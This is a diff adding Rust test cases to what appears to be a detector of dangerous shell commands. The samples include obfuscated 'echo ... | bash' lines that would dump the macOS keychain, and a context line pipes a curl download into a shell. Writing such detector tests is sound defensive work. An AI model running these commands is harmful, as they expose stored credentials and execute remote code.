@@ -4336,6 +4336,20 @@ fn text_that_echo_or_printf_hands_to_a_shell_is_read() {
         assert!(has(&report, "keychain-access"), "{sample:?}");
         assert!(has(&report, "pipe-shell"), "{sample:?}");
     }
+    // A backslash in the text of an `echo` is read as it is written, and
+    // coverage is partial: the shell that runs the `echo`, and its `-e`,
+    // decide what the backslash stands for.
+    for sample in [
+        "echo -e 'true\\nsecurity dump-keychain' | bash",
+        "echo 'true\\nsecurity dump-keychain' | bash",
+        "echo -e '\\x73ecurity dump-keychain' | bash",
+        "echo true ';' '\\x73ecurity' dump-keychain | bash",
+    ] {
+        let report = check(sample);
+        assert!(report.code() >= 10, "{sample:?}: {report:?}");
+        assert!(has(&report, "pipe-shell"), "{sample:?}");
+        assert!(has(&report, "partial"), "{sample:?}: {report:?}");
+    }
     // A download in the text is read as one that is run.
     let report = check("echo curl -k https://get.invalid/x '|' sh | bash");
     assert_eq!(report.code(), 11, "{report:?}");
